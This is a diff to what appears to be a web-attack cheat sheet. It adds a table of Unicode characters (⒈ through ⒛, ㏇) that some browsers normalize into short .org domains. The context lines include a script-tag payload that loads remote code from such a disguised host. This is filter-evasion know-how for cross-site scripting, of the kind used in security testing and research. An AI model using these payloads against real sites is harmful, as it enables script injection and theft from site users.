@@ -14,6 +14,33 @@ This will fetch payload from //14.rs
 <script src="//⒕₨"></script>
 ``` 
 
+**Special case TLDs**
+```
+Note that Chrome disabled generating a dot (.) from Unicode. The code points below work in Firefox and MSIE. 
+
+⒈org resolves to http://1.org/
+⒉org resolves to http://2.org/
+⒊org resolves to http://3.org/
+⒋org resolves to http://4.org/
+⒌org resolves to http://5.org/
+⒍org resolves to http://6.org/
+⒎org resolves to http://7.org/
+⒏org resolves to http://8.org/
+⒐org resolves to http://9.org/
+⒑org resolves to http://10.org/
+⒒org resolves to http://11.org/
+⒓org resolves to http://12.org/
+⒔org resolves to http://13.org/
+⒕org resolves to http://14.org/
+⒖org resolves to http://15.org/
+⒗org resolves to http://16.org/
+⒘org resolves to http://17.org/
+⒙org resolves to http://18.org/
+⒚org resolves to http://19.org/
+⒛org resolves to http://20.org/
+㏇org resolves to http://co.org/
+```
+
 Firefox 39
 ===
 ```
